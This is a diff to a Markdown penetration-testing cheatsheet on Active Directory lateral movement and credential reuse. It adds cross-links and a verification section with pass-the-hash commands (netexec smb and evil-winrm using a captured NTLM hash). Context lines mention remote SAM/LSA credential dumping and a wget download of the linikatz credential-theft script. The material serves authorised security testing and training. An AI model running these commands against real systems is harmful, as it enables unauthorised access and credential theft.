@@ -17,6 +17,8 @@ tags:
 
 > **Scope:** lateral movement and credential reuse in Active Directory. Placeholders: `$HASH`, `$TARGET`, `$USER`, `$DOMAIN`, `$KEYTAB`, `$CCACHE`.
 
+**Related:** [[Windows — Password Attacks Cheatsheet]] · [[Linux — Password Attacks Cheatsheet]] · [[Network Services — Password Attacks Cheatsheet]] · [[Password Attacks - Assessment Cheatsheet|Password Attacks - Assessment Cheatsheet]]
+
 ---
 
 ## 0. Concepts
@@ -37,7 +39,7 @@ Three practical rules that govern all of the below:
 
 ## 1. Getting the Material First
 
-Nothing below works without a hash or ticket. Common sources:
+Nothing below works without a hash or ticket. Common sources (see also [[Windows — Password Attacks Cheatsheet]] and [[Linux — Password Attacks Cheatsheet]] for local extraction workflows):
 
 ```bash
 # Remote SAM/LSA + cached creds (needs local admin or DCSync rights)
@@ -404,7 +406,29 @@ wget https://raw.githubusercontent.com/CiscoCXSecurity/linikatz/master/linikatz.
 
 ---
 
-## 9. Cleanup & OpSec
+## 9. Verification, Cleanup & OpSec
+
+### Verification
+
+```bash
+# Confirm ticket/ccache context
+klist
+```
+
+```cmd
+:: Windows: confirm injected tickets
+klist
+whoami
+hostname
+```
+
+```bash
+# Confirm remote access with the reused material
+netexec smb $TARGET -u "$USER" -H "$HASH" --shares
+evil-winrm -i $TARGET -u "$USER" -H "$HASH"
+```
+
+### Cleanup
 
 ```bash
 klist purge          # Windows: drop all tickets from the session
